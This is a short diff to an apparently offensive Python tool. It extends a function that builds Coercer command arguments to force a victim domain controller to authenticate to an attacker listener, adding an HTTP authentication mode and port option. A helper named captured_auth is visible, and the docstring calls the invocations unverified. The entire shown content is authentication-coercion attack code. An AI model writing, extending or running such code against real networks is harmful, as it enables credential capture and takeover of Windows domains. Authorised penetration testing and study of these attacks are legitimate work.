@@ -96,7 +96,7 @@ def captured_auth(output: str, sam: str) -> bool:
 
 
 def coercion_trigger_argv(method: str, victim_dc: str, listener_host: str,
-                          cfg) -> list[str]:
+                          cfg, *, auth_type: str = "smb", http_port: int = 80) -> list[str]:
     """Build a coercion-trigger argv for ``method`` (UNVERIFIED invocations).
 
     ``auto`` uses the Coercer multiplexer; named methods filter that same
@@ -122,6 +122,8 @@ def coercion_trigger_argv(method: str, victim_dc: str, listener_host: str,
             "--dc-ip", cfg.dc_ip, "-l", listener_host, "-t", victim_dc]
     if method in vectors:
         argv += ["--filter-method-name", vectors[method]]
+    if auth_type == "http":
+        argv += ["--auth-type", "http", "--http-port", str(http_port)]
     return [*argv, "--always-continue"]
 
 
